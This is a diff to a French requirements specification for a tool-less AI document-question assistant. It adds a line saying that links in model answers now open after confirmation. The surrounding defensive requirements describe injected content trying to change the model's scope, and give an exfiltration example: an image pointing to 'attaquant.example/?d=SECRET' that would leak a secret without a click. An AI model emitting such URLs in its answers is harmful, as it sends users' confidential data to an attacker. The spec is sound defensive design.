@@ -324,7 +324,8 @@ Un rôle de base ne remplace pas le rôle d'organisation : il s'y ajoute. Pour �
 - **FR-58** : Rien dans un document, une question ou une réponse du modèle NE DOIT pouvoir changer : le modèle de la conversation, les bases du périmètre, les droits de la personne, ou les capacités de l'agent (qui n'a aucun outil).
   *Pourquoi : D13 : « même influencé, il ne peut rien faire de grave ». Il ne voit que ce que la personne peut lire, et il n'a aucun moyen de faire sortir les données.*
 
-- **FR-59** : L'interface NE DOIT charger aucune image distante contenue dans une réponse, et les liens d'une réponse NE DOIVENT pas être cliquables : leur adresse est affichée comme du texte (D13.3). Les passages, noms de documents et titres de sections DOIVENT être affichés comme du texte brut, jamais interprétés.
+- **FR-59** : L'interface NE DOIT charger aucune image distante contenue dans une réponse, et les liens d'une réponse NE DOIVENT pas être cliquables : leur adresse est affichée comme du texte (D13.3). Les passages, noms de documents et titres de sections DOIVENT être affichés comme du texte brut, jamais interprétés.  
+  *Remplacé par la [025](../025-rendu-des-reponses/spec.md) pour les réponses des modèles : un lien s'ouvre après confirmation. Le reste de cette exigence demeure.*
   *Pourquoi : une réponse contenant une image vers « attaquant.example/?d=SECRET » enverrait le secret sans aucun clic (D13). Un nom de fichier piégé ne doit pas devenir du code dans la page.*
 
 - **FR-60** : Le téléchargement d'un original DOIT le livrer comme un fichier à enregistrer, jamais comme une page affichée par l'application. Un original HTML ou image vectorielle NE DOIT pas pouvoir s'exécuter dans le contexte de l'application.
